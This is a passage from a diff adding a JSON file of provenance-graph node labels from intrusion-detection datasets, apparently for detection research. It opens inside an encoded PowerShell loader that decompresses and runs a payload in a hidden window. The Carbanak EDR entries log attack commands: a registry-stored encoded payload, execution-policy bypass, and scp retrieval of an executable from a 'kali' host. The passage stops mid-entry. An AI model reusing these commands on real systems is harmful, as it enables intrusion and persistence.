QBtAG8AcgB5AFMAdAByAGUAYQBtACgALABbAFMAeQBzAHQAZQBtAC4AQwBvAG4AdgBlAHIAdABdADoAOgBGAHIAbwBtAEIAYQBzAGUANgA0AFMAdAByAGkAbgBnACgAKAAoACcAJwBIADQAcwBJAEEATQBVAEwAMQAyAEkAQwBBADcAVgBYAGIAWQAvAGEAUgAnACcAKwAnACcAaABEACcAJwArACcAJwArAFgAcQBuAC8AdwBZAHEAUQBNAEEAbwBIAE4AcgBpAFgAdQAwAGkAUgBhAHMAUAB4AEYAbQB4AGUALwBIAFoAQQBVAFcAWABzAHQAYgAzAEgAMgBrAHYAcwBOAFIAeABwACsAOQA4ADcAQwAvAGoAdQBvAGwAegBhAHQARgBJAHMAVwBhAHgAMwBaADIAWgBuAG4AMwBsAG0AWgB7ADEAfQBtAEwAMQBHAGUAWQBwAHsAMQB9AEkAZQBDAEgALwA4AC8ASgBOAHcAZQBhAFoAZQA1AGkAVwBDAFcAUABHAEwAcwBGADAAWABLAHIAdABzAHUAcAAzAFcAbgBwAGMAcgBPADYAcAAxAGgAQQArAEMAdQBGAEoAMwB1AHkANQBOAFAASgB5AHUAMwA3AC8AdgBGAEYAbQBHAFUAbgBiACsAYgB2AFEAUgBVAC8ATQBjAEoAUgB1AEMAVQBTADcAVwBoAEQAOABGAE4AMABZAFoAdQBwAHAAcwBIAHAARABQAGgARAArAEUAeQB1ACsATgBQAHEARQBiAGoAMQB6AEUAagBoADMAUABqADUARgB3AHAAYQBZAEIAWAB4AHQAVAAzACsATwBlAE4AYwB3AGQAdwBVAHkAcwAvAHYAWgBiAHQAYgBhADYAawB0AGUATgB1ADAAKwBGAFIAMwBLAHgAYQBoACcAJwArACcAJwA1AHoAaABwAEoARwBRAEUAaQAxAEoAdgB4AFYANAB4AHQAYQB4AHgAMABTAHEAegByADIATQA1AHIAVABrAEQAVgBjAG4ATABaACcAJwArACcAJwBiAEQAVAB2AE4AdgBSAEEAWgBZAEcAMgBQAGQATQBSAGkARwB1AFIAVgBPAE0AegB6AGMAVABMAEUAaQBpAHcAOQBuADQAcQBiAE8AUQB1AEoAVgBSAGgATwBNACsAcQByAFEAWgBDAGgAUABLAC8AVwBoAFIAWABmAFkATABWAGUALwB5AHEAdQBMAHIAdgBQAGkANQBUAGgAQgBEAFcARwBLAFUATQBaADMAWgBrAG8AMgAyAE0AZgA1AFkAMgBCAGwAdwBZAEUAegBWAEcANABCAGkAMgBUAFoAVABpAE4AMQByAFUAYQBpAE8AMwBwAEYAbwBtAFYAdABDAEMAawBMAHYAdwBYAE0ANgBLAEIARABpAFYAMgAzADYAcwBrAHYAbABRAEMAcQBTAG4ATABhAG4AVwBJADYAaQB2AG4AMQBHAGwAUQBFAEgAVABXAHIATAA3AGkANgBJAGsASgBOAFgAaQBlADIAQQBBAEkALwBzAFYAQgBEAEUAcwBHAEgAWgBlAHQAVgB5AGoAMABQAEYARQArAHEAOQBNAEsAQQBwAC8ARgBLAGMAMwB4AFMAZgBlAEQASQBOAFUARgBIAFgAYgAzAEcATQAyAE8AOABGAG0AeABzAHsAMQB9AEwAVgAxAGsAKwBJAEMANQBWAEEAQwB0AFAANgA5ADEAcQBUAFMAMQBXAHUAVwBBAFEAdwBzADMASQBvAEQAdABiAFAAKwBsADgAUQBvAEIASgB3AHAAWAA4AHsAMQB9AGMAeABlAEYATwBFAFgAZABZACsAbwBsADIAQwAvADUASwByADQAVwBFAHgAUQBTAGQATQBLAGoAVQBZAG8AWgA0AEoANQBZAHYAUwB5AHsAMQB9AG8ASQBzAEkAaQBqAHoARwBVAGUAYgBVACsARQByAHQATABzAEgAcwBTAFYAYwByAE0AQQBsAFEAcAB2AG8AUQAxAHgAeQA4AHsAMQB9AHAARABYAHYAbgBUAG0ASABEAGkAeAAnACcAKwAnACcATwBrAHgAMQBsAEEAJwAnACsAJwAnAEIAMgA1ADIALwB7ADEAfQBhAGkAVwBFAEwARQBHAGwAOQBDAFUAegBqAHUAWAB1AC8AQgB1AEUAcQBoADMAaQA1AFgAbABkAG0AQgBhAFEAcABuADUAZABNAEoARgBIAFUARgBBAFgAMQBEAFQASABsAHkAVwAxAFkAUABRADAAcgBEADYANwBxAHgAZQBFAFkAZAAvAEwAVwBXAGwAdQBYAGYAcwBDAHoATQB1AG0ASABaAHIAbQBMAEMAdAA4AGkAQwBrAEEAWQBKAGsANwA1AEcATwBQAGMARAB6AHEAdwB7ADEAfQBBAEgAUwBEAHUAYQBPAEMAbwAzAHIANwA2AEsAUgBzAGMAagBCAEgASQBIAEwATwAwAGgARwBqAEQARABVAFQAQQBaAFoAMABvAEcAZgBwADUAWQBVAFcAdQBZAGkAQQAyAFQASABVAEUASgB5AEoAeQBLAFIAbwA5ADQARQBaAFMASQBTADQAYQBjAHEATwBWAEYASwBLAGkAKwA2AG0AYQBaAEIAbQBmAE8AYwAxAFIASwBPAEYANAA0AEMAYQBFADIAQwAnACcAKwAnACcAVwBWADEAdwBjAEUAWgB7ADEAfQB3AEwARQBFAFEAWgBtAC8AUwA4AFgAdgBxADQAOAA0AEUAcwBuAFEANQBlADQAaQBHAFYAcQByAGIAUQBqADQAKwBTAHYASABNAEwAZgBIAHoAaABCAEwALwBpAGMAMABNAHsAMQB9AFkASQBOAEgATABhAEsASgA1AE8AYgBwAFcAegBqAFYARwBmAE4ATwBjADQASwBrAEsAegAyAEsAWQBFAGoAJwAnACsAJwAnADAAWQBiAGIARQA4AFAATQBDAHIAdwAyAHQAMwAzAHcAVQBmAFIANQBRAGQAUAAzAFkASABUAGQAMwB2ADUATgBOACsANwAwAGIARgBoACsAagB7ADEAfQAzAHgAaQBxAEgANAB3AEMAZABHACcAJwArACcAJwB1AEMAMwAnACcAKwAnACcATQB4AFIAVwBHAGUAcQBEAG0AWgBZADAAcABUAFkAMQB5AFEATAB4AHYAYQBRAEwAWQBiAHEAdwBNAEoAUwB0AEkAaAA5AEkAawAzAEIAaAByAG4ASQBKAFgAdwBZAHUATAByAGYAMQBUADQAZgBXAGoAbgBRAFYARgBFAEcAOQA1AEwAYQBiAGkAdQBUAHQAcgBRAEYAOABCAFoAWQBqAHIAWgBxAFkAQwBUADQAOABEAGkARwBNAFIAVABUAHkAVgB7ADEAfQBiADUAcABvADAASgBIAGUAagB6AG4AegBqAHQAJwAnACsAJwAnAG4AcABMAGwAdwB5AGEAUwBpADgATwBYAFoAcQBiADEANAB0AHUAcwA5AG0AOABEAGIAegArAEwAeQBSAFEATgBSAHEAMABTAE8ARQA1AGMAMgBvAE4ALwBFAFIAcgBOAGgAMAA5AFkASgBZACcAJwArACcAJwB0AEcANQBiADkATgB2ADcATQAnACcAKwAnACcAegAyAG0ANQB0ADkAZQBlACsANQB7ADEAfQB2AHoAQgB0ADUALwBLAEIARwBIADMAdgBCAGIAcABQAE0AOQAwAEYAYgBqAHkAdwB5AGkAMwBSAEwATABmAFIAdQBIAGoAbAB7ADEAfQB4ADMAaQBZAHYAUgBzAE8AbwBwAGIAUgAyAFUAYQB6AGUAKwAyAHcANgBUAHYAMwBTADMAYwAwADkAdQA1AG4AZQA4AFAAUwAyACsATQBIAHYAVABYAHMAeABHAE8AegBOAHoAZQBzAHoAaQBIAGEAOQBFAG0AMgBOAEwAWABCADAAagBXAHkAegBSAEYAMABXAHYARgB4ADAANQBMAEoAKwBQAE4AJwAnACsAJwAnAFcAewAxAH0AYgAwAEsAbwArAHYATABrADQANgBpADYASwBaAG0ATABkAHgAbAA3AEMAZgBiAEoAegB0AHEAUAA3AHAAMgAwAGkAUgB0ADMAagBxAFcAMwBhAEoAZAA4AEoAbQArAFAAWQBMAEQARQAzAHoARAAvAFIANgAzAFkAMgBPADUAbABSAFMAegBxADgAbQBMADEAbwAyADgAYQBNADkAegAvAGMARwBZAGIAZQB6AGwAWQB0AEUATwBaAHIANABwAE8ANQBQAGUAYQBMAHUAeABSAHAAYgA5ADAAQgB0AGIALwBlAFgARQAnACcAKwAnACcAZABPAFAASABoAGUAdQByAGQAagArACsAeAA4AHQAbQB2ADMAbgByAGoAaAA2AEoAUQBkAFgAdQBtAE0AWQA5AHcARQBRAE8ATABDAGQANQB5AEIAeABUAGUAUQBkAHIAcgBoAGYAdABRAG0AKwBvAEEAawA2AGQAawBkAEsAbgBkADMAYQBmAGgAawA0AFMAeQAvAFAAZABkAGYALwBrAEYAKwBEAG8ASgBCAEgAVAA0AHAAagBMADkAdwA0AEQAMgAvAGEARwBrAGEAVQBDADcAdgBPAHAASwBpAHYAVABwAG0ATwAxADcANAAzAHIATwB4ADgAOAAxAGoANwBOACsAcABGADYAQgB5AE0AUAAzAHAAbQBxAFcAVgA0AFAAYgArADIAMwA5ADAAMQA1AEMAWABzAHIAYQBlAHEAMABJAG4AVQBJAGEANwBhADgAcABIAGMANwBiADYAVABzACcAJwArACcAJwBtAHcANwBuAHoAMgBjAGwASAA2AGoAKwBCAE8AegBmAEUAMQBjADMAdwB1AHYAKwBuAHMAZAA0ADcANgBmAHoAWQA5AEMALwBLAHoAYQBKAEkANgBuAGoALwBZAEYANQBJAC8AQgBaAHMANQBxADMAOQBvAGMAMwBrAEEAUQByAEcANgBlAHMAMwBWAHAAWAA5AHEATgBQADIAJwAnACsAJwAnAFkAdwAzAGkAWgA5AC8AcQBoAEQALwBSAFMAWgA4AHEAdwBYAHEAWABwAGIAJwAnACsAJwAnAEgASABvAEUATQB7ADEAfQBkADUAVwBGAHEAawBlACcAJwArACcAJwB6AFgAcQBYAFoAagBXAGwAbQBHAHUASQBJAGwAeAA3AHQAaQBoAEwARQBZAEYANwBBACcAJwArACcAJwB0AHcAawB5AHUAeABXAEMAYQBFACsANwA1AFcAOABxAFUARwBiAFAAagBkAFAAMwBzAHYAdAA0AGMAbQBsADEAMABZADEANABVAG0AdwA5AHQAeABDAHkANgBuADMANwA1AGYAewAxAH0ASQB0AFEATABuAHMAeQBOAE0AJwAnACsAJwAnAFUAbwBqAEYAdABlAGwAeAA3AFkAawBRAGUAdQBUAEgAaQBYAGwAVgBCAGkAKwAvADIAQQBkAHUAagB1AEsASgAyAE4AMQAzAGoAdwBCAGwAOQBJADIATwBkAGsARwBjAHoAewAxAH0AVQBSAFAARgBIAFEAdwBVADMASgBBAGIARgArAHAAdAB7ADEAfQBmAFEAcwAzADIASAB7ADEAfQBMAHgAUgBWAHEALwBiAG4AbQBjAGYAUQAnACcAKwAnACcAMABTAHMAbABMADcARQA2AEgAZQBtAEwAQgBTACsAQQBBAE0AUgBsAE8AdgBlAEoAWABvAHoATQA5AHcATQBBAFYAKwBpAFIAVQBHAEwAOAA0AHYATAB5AEkAVgBJADUAcQA5AGkATQBwAGMAeQBuAGMATQBmAHcARQAvADAASwBaADUANwBsAC8AVwBQADAAdQBHAGsAbAAxAGoAcwAxAFgAawAxADkATwB2AE8AaAAyAFAAKwB6ADAAcgBvAGMAWgB5AEoAbgBRAGYAQQB7ADEAfQA2ADMANABWAGUAQgBlAEcAUwBJAGkAOQBpAEMAMgBFAEIALwBvAGUAWABoAC8AOQBCAG0AQgBUAHMAeQBvAEEATAA1ADYAbgA5AC8AUQAyAGgAZgAxAGYAeQBtAHsAMQB9AHcAQQBBAEEAewAwAH0AewAwAH0AJwAnACkALQBmACcAJwA9ACcAJwAsACcAJwBnACcAJwApACkAKQApACwAWwBTAHkAcwB0AGUAbQAuAEkATwAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgBNAG8AZABlAF0AOgA6AEQAZQBjAG8AbQBwAHIAZQBzAHMAKQApACkALgBSAGUAYQBkAFQAbwBFAG4AZAAoACkAKQApACcAOwAkAHMALgBVAHMAZQBTAGgAZQBsAGwARQB4AGUAYwB1AHQAZQA9ACQAZgBhAGwAcwBlADsAJABzAC4AUgBlAGQAaQByAGUAYwB0AFMAdABhAG4AZABhAHIAZABPAHUAdABwAHUAdAA9ACQAdAByAHUAZQA7ACQAcwAuAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQA9ACcASABpAGQAZABlAG4AJwA7ACQAcwAuAEMAcgBlAGEAdABlAE4AbwBXAGkAbgBkAG8AdwA9ACQAdAByAHUAZQA7ACQAcAA9AFsAUwB5AHMAdABlAG0ALgBEAGkAYQBnAG4AbwBzAHQAaQBjAHMALgBQAHIAbwBjAGUAcwBzAF0AOgA6AFMAdABhAHIAdAAoACQAcwApADsA"
+      }
+    ],
+    "atlasv2_h1": [
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/program files/confer/repux.exe C:/Program Files/Confer/RepUx.exe "
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "file",
+        "label": "c:/program files/mozilla firefox/firefox.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/program files/confer/repux.exe repux.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/svchost.exe C:/Windows/System32/svchost.exe -k WerSvcGroup"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/svchost.exe C:/Windows/system32/svchost.exe -k LocalServiceNoNetwork"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/audiodg.exe C:/Windows/system32/AUDIODG.EXE 0x72c"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "file",
+        "label": "c:/windows/system32/audiodg.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "file",
+        "label": "c:/program files/mozilla firefox/plugin-container.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/svchost.exe C:/Windows/system32/svchost.exe -k netsvcs"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "file",
+        "label": "c:/windows/system32/cmd.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "file",
+        "label": "c:/windows/system32/notepad.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/explorer.exe C:/Windows/Explorer.EXE"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/svchost.exe C:/Windows/system32/svchost.exe -k LocalService"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/services.exe C:/Windows/system32/services.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/svchost.exe C:/Windows/system32/svchost.exe -k LocalServiceAndNoImpersonation"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/lsass.exe C:/Windows/system32/lsass.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/audiodg.exe C:/Windows/system32/AUDIODG.EXE 0x5a0"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/audiodg.exe C:/Windows/system32/AUDIODG.EXE 0xbe0"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "file",
+        "label": "c:/program files/microsoft office/office14/excel.exe"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/dllhost.exe C:/Windows/system32/DllHost.exe /Processid:{AB8902B4-09CA-4BB6-B78D-A8F59079A8D5}"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/program files/wireshark/dumpcap.exe C:/Program Files/Wireshark/dumpcap.exe -D -Z none"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/conhost.exe /??/C:/Windows/system32/conhost.exe 2053507633-53687533-1389400755-128198409431570941519436964005781560901889759445"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/dllhost.exe C:/Windows/system32/DllHost.exe /Processid:{E10F6C3A-F1AE-4ADC-AA9D-2FE65525666E}"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/svchost.exe C:/Windows/system32/svchost.exe -k DcomLaunch"
+      },
+      {
+        "dataset": "atlasv2_h1",
+        "node_type": "subject",
+        "label": "c:/windows/system32/conhost.exe /??/C:/Windows/system32/conhost.exe 19431198121304426019714847350-1545951097560092572-890471196787057702-34255779"
+      }
+    ],
+    "carbanakv2_edr": [
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\wscript.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\wscript.exe wscript.exe  \"C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\\\TransBaseOdbcDriver\\\\TransBaseOdbcDriver.js\""
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\wscript.exe \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\starter.vbs\" "
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"C:\\Windows\\system32\\cmd.exe\" /C echo '[+] Upload Complete' > C:\\Users\\efficientgoldfinch\\AppData\\Local\\Temp\\rad62252.tmp 2>&1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"C:\\Windows\\system32\\cmd.exe\" /C powershell.exe C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\screenshot__.ps1 > C:\\Users\\efficientgoldfinch\\AppData\\Local\\Temp\\rad506EA.tmp 2>&1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"C:\\Windows\\system32\\cmd.exe\" /C powershell.exe C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\screenshot__.ps1 > C:\\Users\\efficientgoldfinch\\AppData\\Local\\Temp\\rad5023D.tmp 2>&1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe powershell.exe  C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\screenshot__.ps1 "
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" "
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"C:\\Windows\\system32\\cmd.exe\" /C REG ADD \"HKCU\\Software\\InternetExplorer\\AppDataLow\\Software\\Microsoft\\InternetExplorer\" /v \"{018247B2CAC14652E}\" /t REG_SZ /f /d H4sIADt8MmYC/2sx/Dmnc9KWyqoKC21LTQ1NfSPP1fIGnzQkDD9qJRp91o4y9dhsUHbWyNjoM7eWgceuK67SLNVhERa7N5ZYV+6YMVXbWhOoMvKjlatR5UqZn4xJxdWlf7mrKio//vgIJI3+7uSTN6xeoWn32TLqs2GSYcWq2fpG7RusP/t+MqhYAzIcaCbUNKcZPN0mVWYxhfaOK/gXKAK1xAHVy1l8LDEEstOAbMtPdR8slAyADEUVRWVrBQtlS2Wj31OjLLVbZyhaKyobfc6ebNzW2q5ifIyP00vN06uyylLf+ON8o59Tb1VWVhl+mG94tKIi7VXRrpN2FnqGH+aZfOi2PGzGH1/bvsbs42ShyoqqCgXrQwG/hCtb1woXWKpraZh4bzTx3mHYusPw8y4wudPiwKSypTPa1ht82CuUaa1g+nmW4edGiwMP7/BJtq0H+rfIoHUbz/wJr0De/z01y+DDDKA3hWqtFcDKqhZsUm9b/7uxik3H6PfeKLUPPUKW1oqCVRlApyoafew28txgfUjxnvac1rWGn3cbfN4PdIDB5w7Dz4tQtbMGKlnqKQtUWlVUWisIVylZHCgOK/VoW68PdD+PiKlE61qgMya4tbe1GlTsNAjYY/Cnh/esdfs8JaFKZcN9OzrO3NBrWw8AFiGSHP4BAAA= > C:\\Users\\efficientgoldfinch\\AppData\\Local\\Temp\\radB8D28.tmp 2>&1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"C:\\Windows\\system32\\cmd.exe\" /C powershell.exe -ExecutionPolicy Bypass -NoExit -File C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\LanCradDriver.ps1 > C:\\Users\\efficientgoldfinch\\AppData\\Local\\Temp\\rad28781.tmp 2>&1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\microsoft.net\\framework64\\v4.0.30319\\csc.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"C:\\Windows\\system32\\cmd.exe\" /C echo '[+] Upload Complete' > C:\\Users\\efficientgoldfinch\\AppData\\Local\\Temp\\radBAB32.tmp 2>&1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe powershell.exe -c C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\rad353F7.ps1"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe \"cmd.exe\" /C C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\smrs.exe > C:\\Users\\efficientgoldfinch\\AppData\\Roaming\\TransbaseOdbcDriver\\MGsCOxPSNK.txt"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd /usr/sbin/sshd -D"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "/usr/bin/bash None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\users\\efficientgoldfinch\\appdata\\roaming\\transbaseodbcdriver\\pscp.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "/usr/bin/scp None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\users\\efficientgoldfinch\\appdata\\roaming\\transbaseodbcdriver\\plink.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "/usr/bin/python3.6 None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\syswow64\\cmd.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\openssh\\ssh.exe None"
+      },
+      {
+        "dataset": "carbanakv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\openssh\\ssh.exe \"C:\\Windows\\System32\\OpenSSH\\ssh.exe\" \"-x\" \"-oForwardAgent=no\" \"-oPermitLocalCommand=no\" \"-oClearAllForwardings=yes\" \"-oRemoteCommand=none\" \"-oRequestTTY=no\" \"-l\" \"kali\" \"--\" \"10.195.179.70\" \"scp -f /home/kali/carbanak/Resources/step5/tiny.exe\""
+      }
+    ],
+    "h051": [
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/radEB31A.tmp/biGuWCmNsuCIG.exe \"C:/Windows/Temp/radEB31A.tmp/biGuWCmNsuCIG.exe\" "
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "53.192.68.50:58888->142.20.56.52:3389"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad076F2.tmp/biGuWCmNsuCIG.exe None"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/radAF010.tmp/biGuWCmNsuCIG.exe None"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "142.20.56.52:49842->53.192.68.50:8080"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "%SystemRoot%/system32/csrss.exe gpupdate.exe /target:user"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "53.192.68.50:8080->142.20.56.52:49886"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/radB895D.tmp/biGuWCmNsuCIG.exe \"C:/Windows/Temp/radB895D.tmp/biGuWCmNsuCIG.exe\" "
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "142.20.56.52:49876->53.192.68.50:8080"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad9DD75.tmp/biGuWCmNsuCIG.exe None"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad95EBC.tmp/biGuWCmNsuCIG.exe None"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad231B5.tmp/biGuWCmNsuCIG.exe \"C:/Windows/Temp/rad231B5.tmp/biGuWCmNsuCIG.exe\" "
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "142.20.56.52:3389->53.192.68.50:58878"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "53.192.68.50:58878->142.20.56.52:3389"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/windows/system32/scdeviceenum.dll"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "142.20.56.52:49838->53.192.68.50:8080"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad640CA.tmp/biGuWCmNsuCIG.exe None"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/radCBB57.tmp/biGuWCmNsuCIG.exe None"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "142.20.56.52:3389->53.192.68.50:58888"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad38E8A.tmp/biGuWCmNsuCIG.exe \"C:/Windows/Temp/rad38E8A.tmp/biGuWCmNsuCIG.exe\" "
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/rad41041.tmp/biGuWCmNsuCIG.exe \"C:/Windows/Temp/rad41041.tmp/biGuWCmNsuCIG.exe\" "
+      },
+      {
+        "dataset": "h051",
+        "node_type": "netflow",
+        "label": "142.20.56.52:50251->53.192.68.50:8000"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/Temp/radE1BA0.tmp/biGuWCmNsuCIG.exe \"C:/Windows/Temp/radE1BA0.tmp/biGuWCmNsuCIG.exe\" "
+      },
+      {
+        "dataset": "h051",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/Users/dcoombes/Downloads/update.exe"
+      },
+      {
+        "dataset": "h051",
+        "node_type": "file",
+        "label": "/Device/HarddiskVolume1/Users/dcoombes/Downloads/update.exe:Zone.Identifier"
+      }
+    ],
+    "h201": [
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:50994->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "subject",
+        "label": "System None"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/system32/svchost.exe None"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:51231"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:50993"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:50721"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:49168"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "132.197.158.98:80->142.20.56.202:50466"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:50995->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
+        "label": "142.20.56.202:50723->132.197.158.98:80"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "subject",
+        "label": "/Device/HarddiskVolume1/Windows/system32/svchost.exe C:/Windows/Explorer.EXE"
+      },
+      {
+        "dataset": "h201",
+        "node_type": "netflow",
